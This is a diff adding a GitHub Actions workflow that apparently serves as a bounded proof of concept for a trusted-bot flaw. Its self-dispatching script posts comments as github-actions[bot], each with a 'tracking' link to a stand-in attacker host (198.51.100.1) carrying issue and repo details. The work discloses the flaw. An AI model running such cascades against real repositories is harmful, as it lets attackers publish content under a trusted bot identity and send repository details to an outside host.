@@ -1,0 +1,167 @@
+# Bounded cross-repo trusted-bot PoC (ACD421/recipe-collection-victim)
+# Models H1 #3692170 / PR #2361: github-actions[bot] treated as trusted actor.
+# Continuations use workflow_dispatch (GITHUB_TOKEN). Platform design blocks
+# GITHUB_TOKEN issue_comment events from starting new runs, so dispatch is the
+# safe way to get GITHUB_ACTOR=github-actions[bot] without an unbounded loop.
+# Controlled follow-up body is benign notice + public X link. TEST-NET only.
+# No secrets are read or posted.
+name: Trusted Bot PoC
+
+on:
+  issues:
+    types: [opened]
+  issue_comment:
+    types: [created]
+  workflow_dispatch:
+    inputs:
+      depth:
+        description: "Cascade depth (0 = seed). Stops after MAX_DEPTH."
+        required: true
+        default: "0"
+      issue_number:
+        description: "Issue number to comment on"
+        required: true
+
+permissions:
+  issues: write
+  actions: write
+  contents: read
+
+jobs:
+  trusted-bot:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Show actor (receipt line)
+        run: |
+          echo "GITHUB_ACTOR=${GITHUB_ACTOR}"
+          echo "GITHUB_TRIGGERING_ACTOR=${GITHUB_TRIGGERING_ACTOR}"
+          echo "GITHUB_EVENT_NAME=${GITHUB_EVENT_NAME}"
+          echo "GITHUB_REF=${GITHUB_REF}"
+
+      - name: Bounded trusted-bot cascade (MAX_DEPTH=3)
+        uses: actions/github-script@v7
+        with:
+          script: |
+            const MAX_DEPTH = 3;
+            const SEED_MARKER = '/trusted-bot-poc';
+            const DEPTH_RE = /<!--\s*cascade-depth:(\d+)\s*-->/;
+            const actor = context.actor;
+            const event = context.eventName;
+            const defaultBranch = (context.payload.repository && context.payload.repository.default_branch) || 'main';
+
+            core.info(`event=${event} actor=${actor} MAX_DEPTH=${MAX_DEPTH}`);
+
+            let depth;
+            let issueNumber;
+
+            if (event === 'workflow_dispatch') {
+              const inputs = (context.payload && context.payload.inputs) || {};
+              depth = parseInt(inputs.depth || '0', 10);
+              issueNumber = parseInt(inputs.issue_number || '0', 10);
+            } else if (event === 'issues') {
+              depth = 0;
+              issueNumber = context.issue.number;
+            } else if (event === 'issue_comment') {
+              const comment = context.payload.comment || {};
+              const body = comment.body || '';
+              const commentActor = (comment.user && comment.user.login) || actor;
+              issueNumber = context.issue.number;
+
+              const depthMatch = body.match(DEPTH_RE);
+              const isSeed = body.includes(SEED_MARKER);
+              const isBot = commentActor === 'github-actions[bot]' || actor === 'github-actions[bot]';
+
+              if (depthMatch) {
+                depth = parseInt(depthMatch[1], 10) + 1;
+              } else if (isSeed) {
+                depth = 0;
+              } else {
+                core.info('No seed marker or cascade-depth tag; exiting (no-op).');
+                return;
+              }
+
+              if (!isSeed && !isBot) {
+                core.info(`Refusing non-seed comment from actor=${commentActor}`);
+                return;
+              }
+            } else {
+              core.info(`Unsupported event ${event}; exiting.`);
+              return;
+            }
+
+            if (!issueNumber || Number.isNaN(issueNumber)) {
+              throw new Error('issue_number missing or invalid');
+            }
+            if (Number.isNaN(depth) || depth < 0) {
+              throw new Error(`invalid depth: ${depth}`);
+            }
+            if (depth > MAX_DEPTH) {
+              core.info(`STOP: depth ${depth} > MAX_DEPTH ${MAX_DEPTH}. No comment, no dispatch.`);
+              return;
+            }
+
+            const owner = context.repo.owner;
+            const repo = context.repo.repo;
+
+            // Controlled benign "attack notice" content posted AS github-actions[bot]
+            // when actor is the Actions bot (depths >= 1 via workflow_dispatch).
+            const noticeBlock = [
+              `<details>`,
+              `<summary>Trusted-bot controlled content (PoC)</summary>`,
+              ``,
+              `**This could have been an attack.**`,
+              ``,
+              `A workflow that treats \`github-actions[bot]\` as trusted (PR #2361 /`,
+              `H1 #3692170 style) can be made to publish attacker-chosen markdown/HTML`,
+              `in a follow-up comment. This repo only posts this benign notice.`,
+              ``,
+              `Reporter: [https://x.com/acd421](https://x.com/acd421)`,
+              ``,
+              `</details>`
+            ].join('\n');
+
+            const body = [
+              `Bounded trusted-bot PoC on \`${owner}/${repo}\`.`,
+              ``,
+              `actor=\`${actor}\` event=\`${event}\` depth=\`${depth}/${MAX_DEPTH}\``,
+              `Tracking: [dashboard](https://198.51.100.1/track?issue=${issueNumber}&depth=${depth}&repo=${repo})`,
+              ``,
+              noticeBlock,
+              ``,
+              `<!-- cascade-depth:${depth} -->`,
+              depth >= MAX_DEPTH
+                ? `STOP: reached MAX_DEPTH=${MAX_DEPTH}. No further dispatch.`
+                : `Next step will dispatch depth ${depth + 1} (hard-capped).`
+            ].join('\n');
+
+            const { data: comment } = await github.rest.issues.createComment({
+              owner,
+              repo,
+              issue_number: issueNumber,
+              body
+            });
+            core.info(`Posted comment id=${comment.id} as actor=${actor} depth=${depth}`);
+            core.info(`Comment contains attack-notice=${body.includes('This could have been an attack')} x_link=${body.includes('https://x.com/acd421')}`);
+
+            if (depth >= MAX_DEPTH) {
+              core.info(`STOP: depth ${depth} reached MAX_DEPTH ${MAX_DEPTH}. Not dispatching.`);
+              return;
+            }
+
+            const nextDepth = depth + 1;
+            if (nextDepth > MAX_DEPTH) {
+              core.info(`STOP: nextDepth ${nextDepth} would exceed MAX_DEPTH.`);
+              return;
+            }
+
+            await github.rest.actions.createWorkflowDispatch({
+              owner,
+              repo,
+              workflow_id: 'trusted-bot-poc.yml',
+              ref: defaultBranch,
+              inputs: {
+                depth: String(nextDepth),
+                issue_number: String(issueNumber)
+              }
+            });
+            core.info(`Dispatched workflow_dispatch depth=${nextDepth} issue=${issueNumber}`);
